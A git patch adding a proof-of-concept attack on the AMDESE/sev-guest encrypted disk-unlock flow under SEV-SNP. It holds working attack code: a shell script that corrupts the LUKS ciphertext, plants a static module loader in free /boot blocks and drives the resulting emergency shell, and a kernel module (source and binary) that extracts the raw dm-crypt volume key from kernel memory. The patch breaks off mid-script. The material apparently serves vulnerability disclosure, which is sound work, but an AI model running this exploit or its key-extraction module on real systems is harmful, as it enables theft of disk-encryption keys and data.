@@ -1,0 +1,739 @@
+From 87a3d2e3e09954d12a8f0513684e51face19bbc3 Mon Sep 17 00:00:00 2001
+From: [Redacted] <[Redacted]>
+Date: Wed, 19 Aug 2026 14:19:32 +0000
+Subject: [PATCH 2/3] add PoC: corrupt, plant, rescue shell, keygrab, verify
+
+---
+ poc/README.md  |  60 +++++++++++
+ poc/boot.sh    |  73 +++++++++++++
+ poc/keygrab.c  | 280 +++++++++++++++++++++++++++++++++++++++++++++++++
+ poc/keygrab.ko | Bin 0 -> 9992 bytes
+ poc/poc.sh     | 213 +++++++++++++++++++++++++++++++++++++
+ 5 files changed, 626 insertions(+)
+ create mode 100644 poc/README.md
+ create mode 100755 poc/boot.sh
+ create mode 100644 poc/keygrab.c
+ create mode 100644 poc/keygrab.ko
+ create mode 100755 poc/poc.sh
+
+diff --git a/poc/README.md b/poc/README.md
+new file mode 100644
+index 0000000..5248296
+--- /dev/null
++++ b/poc/README.md
+@@ -0,0 +1,60 @@
++# sevguest-luks PoC (fork of AMDESE/sev-guest)
++
++Demos a failure mode of the
++[AMDESE/sev-guest](https://github.com/AMDESE/sev-guest) encrypted disk-unlock
++flow, built with the upstream `scripts/create-luks-qemu-img.sh` and run under
++real SEV-SNP.
++
++```
++attacker = disk operator: block access only, NO passphrase
++  1. blind corruption: 512 random bytes onto the ciphertext at sector 32770
++     (the sector that decrypts to the ext4 primary superblock)
++  2. plant: a static payload into the FREE blocks of the unencrypted /boot
++     partition (no file entry - the blocks stay free)
++  3. guest boots: unlock SUCCEEDS -> mount FAILS -> "Dropping to a shell!"
++  4. in the shell: read the dm table (64-byte logon key in kernel memory),
++     read plaintext off the open mapper, run keygrab.ko to recover the raw
++     volume key from the AES-256-XTS key schedules
++  5. verify: the recovered key opens LUKS offline, matching the master key
++```
++
++SEV-SNP protects against the host, not against root code inside the guest.
++
++## Changes vs. upstream
++
++1. **Static key release.** `attestation/cryptsetup-initramfs/get-disk-key`
++   prints a static passphrase instead of doing attestation -> TLS -> wrapped
++   key. Threat model unchanged: the disk operator still does not know it.
++   (`attestation-hook.sh` is a no-op.)
++2. **`scripts/create-luks-qemu-img.sh`**: non-interactive LUKS format,
++   `apt-get update`, serial console, cloud-init disabled.
++3. **`poc/`**: `build.sh`, `setup-sev.sh` (SNP OVMF + identity), `poc.sh`,
++   `keygrab.ko`.
++
++## Build
++
++```bash
++cd poc
++./build.sh          # builds OVMF + identity, then guest.qcow2
++```
++
++Gitignored artifacts: `OVMF_SEV.fd` (set `EDK2_DIR` to an edk2 tree with
++`OvmfPkg/AmdSev/AmdSevX64dbg.dsc`), `id-key.pem`, `id-block.bin`,
++`id-auth.bin`, `guest.qcow2` (from the jammy cloud image).
++
++Layout: `p1=/boot` (ext4), `p2=EFI`, `p3=luks-rootfs` (LUKS2).
++
++## Run
++
++```bash
++cd poc
++./poc.sh            # corrupt -> plant -> boot -> shell -> keygrab -> verify
++FIX=1 ./poc.sh      # panic=1 on the kernel cmdline -> panic/reboot, no shell
++./boot.sh           # boot interactively (serial console on your terminal)
++CORRUPT=1 ./boot.sh # corrupt the superblock first, then drop you in the shell
++```
++
++`boot.sh` boots the guest under SEV-SNP with the serial console attached to
++your terminal (Ctrl-A X to quit). With `CORRUPT=1` the superblock is corrupted
++first so you land in the emergency shell; `FIX=1` appends `panic=1` so the
++guest panics/reboots instead.
+diff --git a/poc/boot.sh b/poc/boot.sh
+new file mode 100755
+index 0000000..e5e8a77
+--- /dev/null
++++ b/poc/boot.sh
+@@ -0,0 +1,73 @@
++#!/bin/bash
++set -euo pipefail
++DIR="$(cd "$(dirname "$0")" && pwd)"
++IMG="$DIR/guest.qcow2"
++SEV_OVMF="$DIR/OVMF_SEV.fd"
++ID_BLOCK="$(cat "$DIR/id-block.bin" 2>/dev/null || true)"
++ID_AUTH="$(cat "$DIR/id-auth.bin" 2>/dev/null || true)"
++
++CORRUPT="${CORRUPT:-0}"
++FIX="${FIX:-0}"
++
++[ -f "$IMG" ] || { echo "missing $IMG - run ./build.sh first"; exit 1; }
++[ -f "$SEV_OVMF" ] || { echo "missing $SEV_OVMF"; exit 1; }
++[ -n "$ID_BLOCK" ] && [ -n "$ID_AUTH" ] || { echo "missing id-block.bin / id-auth.bin"; exit 1; }
++
++nbd_attach() {
++  local d
++  for d in 0 1 2 3 4 5 6 7; do
++    sudo qemu-nbd -c "/dev/nbd$d" "$IMG" 2>/dev/null || continue
++    sleep 2
++    sudo partprobe "/dev/nbd$d" 2>/dev/null || true
++    sudo udevadm settle --timeout=10 2>/dev/null || true
++    echo "/dev/nbd$d"; return 0
++  done
++  echo "no nbd device available" >&2
++  return 1
++}
++
++wait_part() {
++  local nbd=$1 part=$2 t=30
++  while [ "$t" -gt 0 ]; do
++    [ -b "${nbd}p${part}" ] && return 0
++    sudo partprobe "$nbd" 2>/dev/null || true
++    sleep 2; t=$((t-2))
++  done
++  return 1
++}
++
++if [ "$CORRUPT" = "1" ]; then
++  nbd=$(nbd_attach)
++  wait_part "$nbd" 3 || { echo "partition ${nbd}p3 missing"; exit 1; }
++  sudo dd if=/dev/urandom of="${nbd}p3" bs=512 count=1 seek=32770 conv=notrunc status=none
++  sync
++  sudo qemu-nbd -d "$nbd"
++  echo "==> corrupted the ciphertext superblock"
++fi
++
++nbd=$(nbd_attach)
++wait_part "$nbd" 1 || { echo "partition ${nbd}p1 missing"; exit 1; }
++mnt=$(mktemp -d)
++sudo mount "${nbd}p1" "$mnt"
++if [ "$FIX" = "1" ]; then
++  sudo sed -i -e '/^[[:space:]]*linux[[:space:]]/ { / panic=1/ ! s/$/ panic=1/ }' \
++      "$mnt/grub/grub.cfg"
++  echo "==> panic=1 appended to the GRUB kernel command line"
++else
++  sudo sed -i -e 's/[[:space:]]panic=1//' "$mnt/grub/grub.cfg"
++  echo "==> panic=1 removed from the GRUB kernel command line"
++fi
++sudo umount "$mnt" && rmdir "$mnt"
++sudo qemu-nbd -d "$nbd"
++
++echo "==> booting $IMG under SEV-SNP (Ctrl-A X to exit)"
++
++exec qemu-system-x86_64 \
++  -enable-kvm -smp 4 -m 4096 \
++  -drive "file=$IMG,if=virtio" \
++  -machine q35,confidential-guest-support=sev0,memory-backend=ram1 \
++  -cpu EPYC-v4 \
++  -object memory-backend-memfd,id=ram1,size=4096M,share=true,prealloc=false \
++  -object sev-snp-guest,id=sev0,cbitpos=51,reduced-phys-bits=1,policy=0x30000,id-block="$ID_BLOCK",id-auth="$ID_AUTH" \
++  -bios "$SEV_OVMF" \
++  -nographic
+diff --git a/poc/keygrab.c b/poc/keygrab.c
+new file mode 100644
+index 0000000..322b0e7
+--- /dev/null
++++ b/poc/keygrab.c
+@@ -0,0 +1,280 @@
++// SPDX-License-Identifier: GPL-2.0
++/*
++ * keygrab.ko - in-guest PoC payload. Walks the DM structures to dm-crypt's
++ * crypt_config and recovers the raw 64-byte volume key from the AES-256-XTS
++ * key schedules (the raw key is wiped after setkey; the schedules persist).
++ * Struct layouts are verbatim Ubuntu 6.8.0-136-generic.
++ */
++#include <linux/module.h>
++#include <linux/kernel.h>
++#include <linux/blkdev.h>
++#include <linux/device-mapper.h>
++#include <linux/list.h>
++#include <linux/mutex.h>
++#include <linux/percpu_counter.h>
++#include <linux/workqueue.h>
++#include <linux/rbtree.h>
++#include <linux/mempool.h>
++#include <linux/bio.h>
++#include <linux/crypto.h>
++#include <crypto/skcipher.h>
++#include <crypto/aes.h>
++
++MODULE_LICENSE("GPL");
++MODULE_DESCRIPTION("sevguest-luks PoC: read the dm-crypt volume key from kernel memory");
++
++/* ---- verbatim struct layouts, Ubuntu 6.8.0-136-generic ---- */
++#define DM_TABLE_MAX_DEPTH 16
++
++struct mapped_device {
++	struct mutex suspend_lock;
++	struct mutex table_devices_lock;
++	struct list_head table_devices;
++	void __rcu *map;	/* struct dm_table * */
++};
++
++struct dm_table {
++	struct mapped_device *md;
++	enum dm_queue_mode type;
++	unsigned int depth;
++	unsigned int counts[DM_TABLE_MAX_DEPTH];
++	sector_t *index[DM_TABLE_MAX_DEPTH];
++	unsigned int num_targets;
++	unsigned int num_allocated;
++	sector_t *highs;
++	struct dm_target *targets;
++};
++
++/* drivers/md/dm-crypt.c */
++struct dm_crypt_request;
++
++struct iv_benbi_private {
++	int shift;
++};
++struct iv_lmk_private {
++	struct crypto_shash *hash_tfm;
++	u8 *seed;
++};
++struct iv_tcw_private {
++	struct crypto_shash *crc32_tfm;
++	u8 *iv_seed;
++	u8 *whitening;
++};
++struct iv_elephant_private {
++	struct crypto_skcipher *tfm;
++};
++
++struct crypt_iv_operations {
++	int (*ctr)(struct crypt_config *cc, struct dm_target *ti, const char *opts);
++	void (*dtr)(struct crypt_config *cc);
++	int (*init)(struct crypt_config *cc);
++	int (*wipe)(struct crypt_config *cc);
++	int (*generator)(struct crypt_config *cc, u8 *iv,
++			 struct dm_crypt_request *dmreq);
++	int (*post)(struct crypt_config *cc, u8 *iv,
++		    struct dm_crypt_request *dmreq);
++};
++
++struct crypt_config {
++	struct dm_dev *dev;
++	sector_t start;
++	struct percpu_counter n_allocated_pages;
++	struct workqueue_struct *io_queue;
++	struct workqueue_struct *crypt_queue;
++	spinlock_t write_thread_lock;
++	struct task_struct *write_thread;
++	struct rb_root write_tree;
++	char *cipher_string;
++	char *cipher_auth;
++	char *key_string;
++	const struct crypt_iv_operations *iv_gen_ops;
++	union {
++		struct iv_benbi_private benbi;
++		struct iv_lmk_private lmk;
++		struct iv_tcw_private tcw;
++		struct iv_elephant_private elephant;
++	} iv_gen_private;
++	u64 iv_offset;
++	unsigned int iv_size;
++	unsigned short sector_size;
++	unsigned char sector_shift;
++	union {
++		struct crypto_skcipher **tfms;
++		struct crypto_aead **tfms_aead;
++	} cipher_tfm;
++	unsigned int tfms_count;
++	unsigned long cipher_flags;
++	unsigned int dmreq_start;
++	unsigned int per_bio_data_size;
++	unsigned long flags;
++	unsigned int key_size;
++	unsigned int key_parts;
++	unsigned int key_extra_size;
++	unsigned int key_mac_size;
++	unsigned int integrity_tag_size;
++	unsigned int integrity_iv_size;
++	unsigned int on_disk_tag_size;
++	unsigned int tag_pool_max_sectors;
++	mempool_t tag_pool;
++	mempool_t req_pool;
++	mempool_t page_pool;
++	struct bio_set bs;
++	struct mutex bio_alloc_lock;
++	u8 *authenc_key;
++	u8 key[];		/* the raw volume key */
++};
++
++/* crypto/xts.c */
++struct xts_tfm_ctx {
++	struct crypto_skcipher *child;
++	struct crypto_cipher *tweak;
++};
++
++/* include/crypto/internal/cipher.h (not exported; layout is trivial) */
++struct crypto_cipher {
++	struct crypto_tfm base;
++};
++
++/* arch/x86/crypto/aesni-intel_glue.c: the xts-aes-aesni skcipher ctx IS the
++ * two expanded schedules, no pointer chain. The driver aligns the ctx with
++ * aes_align_addr() - replicate that exact computation. */
++#define AESNI_ALIGN 16
++
++struct aesni_xts_ctx {
++	struct crypto_aes_ctx tweak_ctx __aligned(16);
++	struct crypto_aes_ctx crypt_ctx __aligned(16);
++};
++
++static inline void *aes_align_addr(void *addr)
++{
++	if (crypto_tfm_ctx_alignment() >= AESNI_ALIGN)
++		return addr;
++	return PTR_ALIGN(addr, AESNI_ALIGN);
++}
++
++/* crypto/cryptd.c: the async wrapper ctx */
++struct cryptd_skcipher_ctx {
++	refcount_t refcnt;
++	struct crypto_sync_skcipher *child;
++};
++
++static void hexout(const u8 *p, size_t n, char *buf)
++{
++	int i;
++	for (i = 0; i < n; i++)
++		sprintf(buf + i * 2, "%02x", p[i]);
++	buf[n * 2] = '\0';
++}
++
++static int dm_walk_key(void)
++{
++	struct bdev_handle *bh;
++	struct mapped_device *md;
++	struct dm_table *tbl;
++	struct crypt_config *cc = NULL;
++	struct dm_target *ti;
++	struct crypto_skcipher *sk;
++	struct crypto_tfm *base, *cbase, *sbase;
++	struct xts_tfm_ctx *xctx;
++	struct cryptd_skcipher_ctx *cctx;
++	struct aesni_xts_ctx *ax;
++	unsigned int i;
++	char c1[65], t1[65], combo[129];
++
++	bh = bdev_open_by_dev(MKDEV(252, 0), BLK_OPEN_READ, NULL, NULL);
++	if (IS_ERR(bh)) {
++		pr_err("keygrab: bdev_open_by_dev(dm-0) failed: %ld\n", PTR_ERR(bh));
++		return -1;
++	}
++
++	md = (void *)bh->bdev->bd_disk->private_data;
++	tbl = (void *)md->map;	/* RCU annotation elided: the table is live */
++	if (!tbl || !tbl->targets) {
++		pr_err("keygrab: no dm table\n");
++		goto out;
++	}
++
++	for (i = 0; i < tbl->num_targets; i++) {
++		ti = &tbl->targets[i];
++		if (ti->type && ti->type->name &&
++		    strcmp(ti->type->name, "crypt") == 0) {
++			cc = (void *)ti->private;
++			break;
++		}
++	}
++	if (!cc) {
++		pr_err("keygrab: no crypt target in dm-0 table\n");
++		goto out;
++	}
++
++	if (cc->key_size == 0 || cc->key_size > 512) {
++		pr_err("keygrab: implausible key_size %u\n", cc->key_size);
++		goto out;
++	}
++
++	if (!cc->cipher_tfm.tfms || !cc->cipher_tfm.tfms[0]) {
++		pr_err("keygrab: no cipher tfm\n");
++		goto out;
++	}
++
++	/* hop 1: xts(aes) template ctx -> child skcipher (cryptd-wrapped) */
++	sk = cc->cipher_tfm.tfms[0];
++	base = crypto_skcipher_tfm(sk);
++	pr_info("keygrab: skcipher alg=%s/%s\n", base->__crt_alg->cra_name,
++		base->__crt_alg->cra_driver_name);
++	xctx = (void *)base->__crt_ctx;
++	if (!xctx->child) {
++		pr_err("keygrab: no xts child\n");
++		goto out;
++	}
++
++	/* hop 2: cryptd ctx -> sync skcipher (the real __xts(aes)) */
++	cbase = crypto_skcipher_tfm(xctx->child);
++	if (strstr(cbase->__crt_alg->cra_driver_name, "cryptd")) {
++		cctx = (void *)cbase->__crt_ctx;
++		if (!cctx->child) {
++			pr_err("keygrab: no cryptd child\n");
++			goto out;
++		}
++		sbase = crypto_skcipher_tfm(&cctx->child->base);
++	} else {
++		sbase = cbase;
++	}
++
++	/* hop 3: aesni ctx -> the two expanded schedules; the first 32 bytes
++	 * of each key_enc[] ARE the raw key halves */
++	if (!strstr(sbase->__crt_alg->cra_driver_name, "aesni")) {
++		pr_err("keygrab: unexpected inner driver %s\n",
++			sbase->__crt_alg->cra_driver_name);
++		goto out;
++	}
++	ax = aes_align_addr(sbase->__crt_ctx);
++	hexout((const u8 *)ax->crypt_ctx.key_enc, 32, c1);
++	hexout((const u8 *)ax->tweak_ctx.key_enc, 32, t1);
++	pr_info("keygrab: crypt_half=%s\n", c1);
++	pr_info("keygrab: tweak_half=%s\n", t1);
++	memcpy(combo, c1, 64);
++	memcpy(combo + 64, t1, 64);
++	combo[128] = '\0';
++	pr_info("keygrab: key=%s\n", combo);
++
++	bdev_release(bh);
++	return 0;
++
++out:
++	bdev_release(bh);
++	return -1;
++}
++
++static int __init keygrab_init(void)
++{
++	dm_walk_key();
++	return 0;
++}
++
++static void __exit keygrab_exit(void)
++{
++}
++
++module_init(keygrab_init);
++module_exit(keygrab_exit);
+diff --git a/poc/keygrab.ko b/poc/keygrab.ko
+new file mode 100644
+index 0000000000000000000000000000000000000000..0e1bbe8fef8b66ab5042cb75f2f425a314d9bf83
+GIT binary patch
+literal 9992
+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
+
+literal 0
+HcmV?d00001
+
+diff --git a/poc/poc.sh b/poc/poc.sh
+new file mode 100755
+index 0000000..50841a8
+--- /dev/null
++++ b/poc/poc.sh
+@@ -0,0 +1,213 @@
++#!/bin/bash
++set -euo pipefail
++DIR="$(cd "$(dirname "$0")" && pwd)"
++IMG="$DIR/guest.qcow2"
++SEV_OVMF="$DIR/OVMF_SEV.fd"
++ID_BLOCK="$(cat "$DIR/id-block.bin" 2>/dev/null || true)"
++ID_AUTH="$(cat "$DIR/id-auth.bin" 2>/dev/null || true)"
++PASS=testpassphrase
++LOG="$DIR/logs"
++mkdir -p "$LOG"
++sock=/tmp/sevguest-serial.sock
++
++say()  { printf '\n==> %s\n' "$*"; }
++
++cleanup() {
++  pkill -f "qemu-system.*guest.qcow2" 2>/dev/null || true
++  for d in 0 1 2 3 4 5 6 7; do sudo qemu-nbd -d "/dev/nbd$d" 2>/dev/null || true; done
++  sudo cryptsetup close recovered 2>/dev/null || true
++  rm -f "$LOG/sevguest-key"
++}
++trap cleanup EXIT
++
++qemu_base=(-enable-kvm -smp 4 -m 4096 -drive "file=$IMG,if=virtio")
++qemu_sev=(-machine q35,confidential-guest-support=sev0,memory-backend=ram1 -cpu EPYC-v4
++  -object memory-backend-memfd,id=ram1,size=4096M,share=true,prealloc=false
++  -object sev-snp-guest,id=sev0,cbitpos=51,reduced-phys-bits=1,policy=0x30000,id-block="$ID_BLOCK",id-auth="$ID_AUTH"
++  -bios "$SEV_OVMF")
++
++boot_guest() {
++  local logfile=${1:?}
++  qemu-system-x86_64 "${qemu_base[@]}" "${qemu_sev[@]}" \
++    -chardev "socket,id=ser0,path=$sock,server=on,wait=off,logfile=$logfile" \
++    -serial chardev:ser0 \
++    -monitor none \
++    -nographic >/dev/null 2>&1 &
++}
++
++nbd_attach() {
++  local d attempt sz
++  for attempt in 1 2 3 4 5; do
++    for d in 0 1 2 3 4 5 6 7; do
++      sudo qemu-nbd -c "/dev/nbd$d" "$1" 2>/dev/null || { sleep 1; continue; }
++      sleep 2
++      sz=$(cat "/sys/block/nbd$d/size" 2>/dev/null || echo 0)
++      if [ -n "$sz" ] && [ "$sz" -gt 0 ]; then
++        sudo partprobe "/dev/nbd$d" 2>/dev/null || true
++        sudo udevadm settle --timeout=10 2>/dev/null || true
++        echo "/dev/nbd$d"; return 0
++      fi
++      sudo qemu-nbd -d "/dev/nbd$d" 2>/dev/null || true
++    done
++    sleep 3
++  done
++  echo "   nbd_attach: no device available" >&2
++  return 1
++}
++
++wait_blk() {
++  local t=$2 dev="${1%p*}"
++  while [ "$t" -gt 0 ]; do
++    [ -b "$1" ] && return 0
++    sudo partprobe "$dev" 2>/dev/null || true
++    sudo udevadm settle --timeout=10 2>/dev/null || true
++    [ -b "$1" ] && return 0
++    sleep 2; t=$((t-2))
++  done
++  return 1
++}
++
++corrupt() {
++  say "Step 1/4 - corrupt the ciphertext superblock (blind write)"
++  local nbd
++  nbd=$(nbd_attach "$IMG")
++  wait_blk "${nbd}p3" 30 || { echo "   partition ${nbd}p3 missing"; exit 1; }
++  # LUKS data at sector 32768, ext4 superblock at +1024 bytes
++  sudo dd if=/dev/urandom of="${nbd}p3" bs=512 count=1 seek=32770 conv=notrunc status=none
++  sync
++  echo "   [blind write] 512 bytes at sector 32770"
++  sudo qemu-nbd -d "$nbd"
++}
++
++send_cmd() {
++  local t=${2:-120} before after
++  before=$(grep -ac "(initramfs)" "$LOG/corrupt-boot.log" || true)
++  printf '%s\n' "$1" | nc -U -q1 "$sock" >/dev/null 2>&1 || true
++  while [ "$t" -gt 0 ]; do
++    sleep 2; t=$((t-2))
++    after=$(grep -ac "(initramfs)" "$LOG/corrupt-boot.log" || true)
++    [ "$after" -gt "$before" ] && return 0
++  done
++  return 1
++}
++
++build_payload() {
++  [ -f "$DIR/keygrab.ko" ] || { echo "   missing keygrab.ko"; exit 1; }
++  cp "$DIR/keygrab.ko" "$LOG/keygrab.ko"
++  (cd "$LOG" && xxd -i keygrab.ko > keygrab.ko.h)
++  cat > "$LOG/payload.c" <<'CEOF'
++#include <stdio.h>
++#include <string.h>
++#include <sys/syscall.h>
++#include <unistd.h>
++
++#include "keygrab.ko.h"
++
++int main(void) {
++    int fd = (int)syscall(SYS_memfd_create, "keygrab", 0);
++    if (fd < 0) { printf("memfd_create failed\n"); return 1; }
++    size_t left = keygrab_ko_len;
++    const unsigned char *p = keygrab_ko;
++    while (left > 0) {
++        ssize_t n = write(fd, p, left);
++        if (n <= 0) { close(fd); return 1; }
++        p += n; left -= n;
++    }
++    long r = syscall(SYS_finit_module, fd, "", 0);
++    close(fd);
++    return r == 0 ? 0 : 1;
++}
++CEOF
++  gcc -O2 -static -o "$LOG/payload" "$LOG/payload.c"
++}
++
++plant_payload() {
++  say "Step 2/4 - plant payload in /boot free blocks"
++  local nbd need first
++  build_payload
++  nbd=$(nbd_attach "$IMG")
++  wait_blk "${nbd}p1" 30 || { echo "   partition ${nbd}p1 missing"; exit 1; }
++  need=$(( ($(stat -c%s "$LOG/payload") + 4095) / 4096 ))
++  first=$(sudo dumpe2fs "${nbd}p1" 2>/dev/null | awk -v need="$need" \
++    '/Free blocks:/{if(!found){for(i=3;i<=NF;i++){gsub(/,/,"",$i); split($i,a,"-"); if(a[2]!="" && a[2]-a[1]+1>=need){print a[1]; exit}}}}')
++  [ -n "$first" ] || { echo "   no free-block run found on /boot"; exit 1; }
++  sudo dd if="$LOG/payload" of="${nbd}p1" bs=4096 seek=$((10#$first)) conv=notrunc status=none
++  sync
++  PLANT_BLOCK=$((10#$first)); PLANT_COUNT=$need
++  echo "   [planted] $(stat -c%s "$LOG/payload") bytes at blocks $PLANT_BLOCK..$((PLANT_BLOCK+PLANT_COUNT-1))"
++  sudo qemu-nbd -d "$nbd"
++}
++
++
++observe_rescue() {
++  say "Step 3/4 - boot corrupted guest: unlock OK, mount fails, emergency shell"
++  rm -f "$sock"
++  boot_guest "$LOG/corrupt-boot.log"
++  for _ in $(seq 1 60); do grep -aq "(initramfs)" "$LOG/corrupt-boot.log" && break; sleep 3; done
++  sleep 2
++  send_cmd "ls -l /dev/mapper/"
++  send_cmd "mount /dev/mapper/luks-rootfs /root"
++  send_cmd "dmsetup table luks-rootfs"
++  send_cmd "dd if=/dev/mapper/luks-rootfs of=/dev/null count=1"
++  send_cmd "echo plaintext_read=\$?"
++  send_cmd "dd if=/dev/vda1 of=/tmp/kg bs=4096 skip=$PLANT_BLOCK count=$PLANT_COUNT"
++  send_cmd "chmod +x /tmp/kg"
++  send_cmd "/tmp/kg" 120
